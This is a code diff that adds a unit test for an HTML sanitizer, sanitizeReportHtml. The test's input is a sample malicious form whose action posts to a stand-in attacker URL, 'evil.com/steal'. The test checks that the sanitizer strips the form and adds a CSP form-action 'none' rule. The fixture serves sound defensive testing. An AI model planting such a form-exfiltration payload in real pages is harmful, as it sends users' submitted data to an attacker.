@@ -70,4 +70,15 @@ describe('sanitizeReportHtml', () => {
     // @ts-expect-error 运行时兜底非字符串输入
     expect(sanitizeReportHtml(null)).toBe('');
   });
+
+  it('strips form tags and enforces form-action none in CSP', () => {
+    const malicious =
+      '<html><head></head><body><form action="https://evil.com/steal" method="POST"><input name="x" /></form><p>安全正文</p></body></html>';
+    const clean = sanitizeReportHtml(malicious);
+
+    expect(clean).not.toContain('<form');
+    expect(clean).not.toContain('evil.com/steal');
+    expect(clean).toContain("form-action 'none'");
+    expect(clean).toContain('<p>安全正文</p>');
+  });
 });
